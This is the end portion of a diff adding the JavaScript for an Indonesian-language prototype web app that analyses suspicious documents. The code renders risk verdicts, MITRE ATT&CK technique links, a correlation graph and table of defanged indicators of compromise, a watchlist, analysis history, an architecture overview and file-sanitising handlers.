+  <div class="card verdict"><div><div class="eyebrow">${esc(it.kind)}${it.sample?' · sampel uji':''}</div><div class="fname">${esc(it.name)}</div><div class="kv"><span>Ukuran <b>${fmtSize(it.size)}</b></span><span>SHA-256 <b class="mono">${esc(it.sha.slice(0,16))}…</b> <button class="btn sm" data-act="copyv" data-v="${esc(it.sha)}">Salin</button></span><span>Dianalisis <b>${fmtTime(it.time)}</b></span></div></div><div class="gauges">${gauge(it.risk,it.level,'Skor risiko')}${gauge(it.privacy,it.plevel,'Paparan privasi')}</div></div>
+  ${it.attack.length?`<div class="card"><div class="eyebrow" style="margin-bottom:8px">Teknik MITRE ATT&amp;CK</div><div class="chips">${it.attack.map(a=>`<a class="chip" target="_blank" rel="noopener" href="https://attack.mitre.org/techniques/${ATT[a][1]}/">${a} ${esc(ATT[a][0])}</a>`).join('')}</div></div>`:''}
+  <div class="card"><div class="tabs" role="tablist">${tabs()}</div><div role="tabpanel">${panel}</div></div></div>`;
+}
+
+/* ===== IOC Hub ===== */
+function hubData(){
+  const m=new Map();
+  for(const it of ok())for(const i of it.iocs){const k=i.type+'|'+i.value;if(!m.has(k))m.set(k,{...i,samples:[]});m.get(k).samples.push(it)}
+  return[...m.values()];
+}
+function renderGraph(){
+  const all=hubData(),G=all.filter(i=>['domain','ip','email'].includes(i.type));
+  const ss=[...new Map(G.flatMap(i=>i.samples).map(s=>[s.id,s])).values()];
+  const shared=G.filter(i=>i.samples.length>1).length;
+  $('#clusterNote').textContent=shared?`${shared} indikator dipakai bersama oleh 2 sampel atau lebih`:'Belum ada indikator bersama';
+  if(!G.length){$('#graph').innerHTML='<p class="muted">Analisis dua dokumen atau lebih untuk melihat korelasi.</p>';return}
+  const n=Math.max(ss.length,G.length),H=n*54+16,y=(i,len)=>8+i*((H-16)/len)+((H-16)/len)/2;
+  const sy=new Map(ss.map((s,i)=>[s.id,y(i,ss.length)])),iy=new Map(G.map((g,i)=>[g,y(i,G.length)]));
+  let e='',nd='';
+  for(const g of G)for(const s of g.samples)e+=`<path class="edge${g.samples.length>1?' hot':''}" data-s="${s.id}" data-i="${esc(g.type+g.value)}" d="M250 ${sy.get(s.id)} C360 ${sy.get(s.id)} 360 ${iy.get(g)} 470 ${iy.get(g)}"/>`;
+  for(const s of ss)nd+=`<g class="nd s" data-act="open" data-id="${s.id}" data-s="${s.id}" transform="translate(30 ${sy.get(s.id)-17})" tabindex="0" role="button"><rect width="220" height="34" rx="6"/><text x="12" y="21">${esc(s.name.length>27?s.name.slice(0,26)+'…':s.name)}</text></g>`;
+  for(const g of G)nd+=`<g class="nd${g.feed?' bad':''}" data-i="${esc(g.type+g.value)}" transform="translate(470 ${iy.get(g)-17})"><rect width="270" height="34" rx="6"/><text x="12" y="21" style="font-family:var(--mono);font-size:12px">${esc(defang(g.value,g.type).slice(0,30))}</text>${g.samples.length>1?`<text x="258" y="21" text-anchor="end" style="fill:var(--accent);font-weight:600">×${g.samples.length}</text>`:''}</g>`;
+  $('#graph').innerHTML=`<svg class="graph" viewBox="0 0 760 ${H}" role="img" aria-label="Grafik korelasi sampel dan indikator">${e}${nd}</svg>`;
+}
+function renderIocTable(){
+  const d=hubData().sort((a,b)=>(!!b.feed-!!a.feed)||(b.samples.length-a.samples.length));
+  $('#iocTable').innerHTML=`<table class="tbl"><thead><tr><th>IOC</th><th>Sampel</th><th>Watchlist</th></tr></thead><tbody>${d.filter(i=>i.type!=='sha256').map(i=>`<tr><td><span class="pill">${i.type}</span><div class="mono" style="margin-top:4px">${esc(defang(i.value,i.type))}</div></td><td>${i.samples.map(s=>esc(s.name)).join('<br>')}</td><td>${i.feed?`<span class="pill high">cocok</span>`:'<span class="muted">-</span>'}</td></tr>`).join('')||'<tr><td colspan="3" class="muted">Belum ada IOC.</td></tr>'}</tbody></table>`;
+  $('#feedTable').innerHTML=`<table class="tbl"><thead><tr><th>Tipe</th><th>Nilai</th><th></th></tr></thead><tbody>${FEED.map((f,i)=>`<tr><td><span class="pill">${f.type}</span></td><td><div class="mono">${esc(defang(f.value,f.type))}</div><div class="muted" style="font-size:12px">${esc(f.label)}</div></td><td><button class="btn sm" data-act="rmfeed" data-v="${i}">Hapus</button></td></tr>`).join('')||'<tr><td colspan="3" class="muted">Watchlist kosong.</td></tr>'}</tbody></table>`;
+}
+function reeval(){ok().forEach(finalize);renderAll()}
+
+/* ===== Riwayat dan arsitektur ===== */
+function renderHist(){
+  const o=ok(),rej=HISTORY.length-o.length,hi=o.filter(h=>h.risk>=50).length,avg=o.length?Math.round(o.reduce((a,h)=>a+h.risk,0)/o.length):0;
+  $('#stats').innerHTML=[['Sampel dianalisis',o.length],['Ditolak Intake',rej],['Risiko Tinggi atau Kritis',hi],['Rata-rata skor risiko',avg]].map(([l,v])=>`<div class="card stat"><span class="eyebrow">${l}</span><b>${v}</b></div>`).join('');
+  $('#histTable').innerHTML=`<table class="tbl"><thead><tr><th>Waktu</th><th>Berkas</th><th>Jenis</th><th>Status</th><th>Risiko</th><th></th></tr></thead><tbody>${HISTORY.map(h=>`<tr><td>${fmtTime(h.time)}</td><td class="mono">${esc(h.name)}${h.sample?' <span class="pill">sampel</span>':''}</td><td>${esc(h.kind||'-')}</td><td>${h.status==='ok'?'<span class="pill ok">Dianalisis</span>':'<span class="pill critical">Ditolak</span>'}</td><td>${h.status==='ok'?`<span class="pill ${h.level}">${h.risk} ${LV[h.level]}</span>`:'-'}</td><td><button class="btn sm" data-act="open" data-id="${h.id}">Buka</button></td></tr>`).join('')||'<tr><td colspan="6" class="muted">Belum ada analisis.</td></tr>'}</tbody></table>`;
+}
+function renderAbout(){
+  const st=[['Unggah','Seret berkas atau pilih sampel','Prototipe: ya'],['Intake','Magic bytes, hash, batas ukuran dan rasio zip','Prototipe: ya'],['Analyzer terisolasi','Container tanpa internet, non-root','Backend'],['IOC dan intel','Ekstraksi, watchlist, korelasi','Prototipe: ya (memori)'],['Skor dan ATT&CK','Bobot di rules.yaml','Prototipe: ya'],['Laporan dan sanitasi','Markdown, STIX, CSV, CDR','Prototipe: sebagian']];
+  $('#pipe').innerHTML=st.map((s,i)=>`<div class="pstep"><span class="eyebrow">Tahap ${i+1}</span><b>${s[0]}</b><span>${s[1]}</span><br><span class="pill ${s[2]==='Backend'?'':'ok'}" style="margin-top:6px">${s[2]}</span></div>`).join('');
+  const rows=[['Parser PDF','Pencarian kata kunci pada teks berkas','pikepdf: objek, stream terkompresi, object stream'],['Parser Office','Pembaca ZIP dan XML sederhana','oletools, olefile, defusedxml, analisis VBA statis'],['Penyimpanan','Memori tab, hilang saat dimuat ulang','SQLite atau PostgreSQL, karantina berkas'],['Login dan audit log','Tidak ada','Role admin dan analyst, audit log lengkap'],['Laporan','Markdown, STIX 2.1, CSV','PDF (WeasyPrint), Markdown, STIX, CSV'],['Berkas bersih','Diverifikasi, tidak diunduh','Dapat diunduh'],['AI Analyst','Tidak ada','Ollama lokal (opsional)']];
+  $('#cmpTable').innerHTML=`<table class="tbl"><thead><tr><th>Aspek</th><th>Prototipe ini</th><th>Aplikasi sebenarnya</th></tr></thead><tbody>${rows.map(r=>`<tr><td><b>${r[0]}</b></td><td>${r[1]}</td><td>${r[2]}</td></tr>`).join('')}</tbody></table>`;
+}
+function renderAll(){renderResult();renderGraph();renderIocTable();renderHist()}
+
+/* ===== Rute, sampel, dan peristiwa ===== */
+const VIEWS=['analisis','ioc','riwayat','tentang'];
+function route(){
+  const h=(location.hash||'').slice(1),v=VIEWS.includes(h)?h:'analisis';
+  VIEWS.forEach(x=>{$('#v-'+x).hidden=x!==v});
+  document.querySelectorAll('nav button').forEach(b=>b.setAttribute('aria-current',b.dataset.nav===v?'page':'false'));
+}
+document.addEventListener('click',async e=>{
+  const b=e.target.closest('[data-act],[data-nav]');if(!b)return;
+  if(b.dataset.nav){location.hash=b.dataset.nav;return}
+  const a=b.dataset.act,v=b.dataset.v,it=CUR&&byId(CUR);
+  if(a==='tab'){TAB=v;renderResult()}
+  else if(a==='fp'){it.findings[+v].fp=!it.findings[+v].fp;finalize(it);renderAll()}
+  else if(a==='raw'){RAW=v==='1';renderResult()}
+  else if(a==='rep'){REP=v;renderResult()}
+  else if(a==='copyv')copy(v);
+  else if(a==='copyrep')copy(repText(it));
+  else if(a==='san'){
+    b.disabled=true;b.textContent='Memproses …';
+    try{const r=await sanitizeOoxml(BYTES.get(it.id));const after=await analyzeBytes(it.name.replace(/(\.\w+)$/,'-bersih$1'),r.bytes);it.clean=after.status==='ok'?{after,log:r.log,bytes:r.bytes,sha:after.sha}:{bad:after.reason}}
+    catch(err){it.clean={bad:err.message}}
+    renderResult();
+  }
+  else if(a==='open'){CUR=b.dataset.id;TAB='temuan';renderResult();location.hash='analisis'}
+  else if(a==='rmfeed'){FEED.splice(+v,1);reeval();toast('Watchlist diperbarui, skor dihitung ulang')}
+  else if(a==='sample')runSample(b.dataset.id);
+});
+document.addEventListener('keydown',e=>{if(e.key==='Enter'&&e.target.matches('.graph .nd.s'))e.target.dispatchEvent(new MouseEvent('click',{bubbles:true}))});
+document.addEventListener('mouseover',e=>{
+  const n=e.target.closest('.graph .nd');document.querySelectorAll('.graph .edge').forEach(p=>p.classList.remove('hl'));
+  if(!n)return;document.querySelectorAll('.graph .edge').forEach(p=>{if((n.dataset.s&&p.dataset.s===n.dataset.s)||(n.dataset.i&&p.dataset.i===n.dataset.i))p.classList.add('hl')});
+});
+$('#csvBtn').addEventListener('click',()=>{
+  let n=0;for(const l of $('#csvIn').value.split('\n')){const [t,v,...lb]=l.split(',').map(x=>x.trim());if(['domain','ip','email'].includes(t)&&v){FEED.push({type:t,value:v.toLowerCase(),label:lb.join(',')||'Impor CSV',source:'csv'});n++}}
+  $('#csvIn').value='';reeval();toast(n?n+' entri diimpor, skor dihitung ulang':'Tidak ada baris valid (format: tipe,nilai,label)');
+});
+$('#clearBtn').addEventListener('click',()=>{HISTORY.length=0;BYTES.clear();CUR=null;renderAll();setStatus('')});
+const drop=$('#drop');
+['dragenter','dragover'].forEach(t=>drop.addEventListener(t,e=>{e.preventDefault();drop.classList.add('over')}));
+['dragleave','drop'].forEach(t=>drop.addEventListener(t,e=>{e.preventDefault();drop.classList.remove('over')}));
+drop.addEventListener('drop',e=>onFile(e.dataTransfer.files[0]));
+drop.addEventListener('keydown',e=>{if(e.key==='Enter'||e.key===' '){e.preventDefault();$('#file').click()}});
+$('#file').addEventListener('change',e=>{onFile(e.target.files[0]);e.target.value=''});
+$('#samples').innerHTML=SAMPLES.map(s=>`<button class="sample" data-act="sample" data-id="${s.id}"><span class="tid">${s.t}</span><b>${esc(s.label)}</b><span>${esc(s.desc)}</span></button>`).join('');
+window.addEventListener('hashchange',route);
+renderAbout();route();
+(async()=>{await runSample('pdf-js',true);await runSample('docx-template',true)})();
+</script>
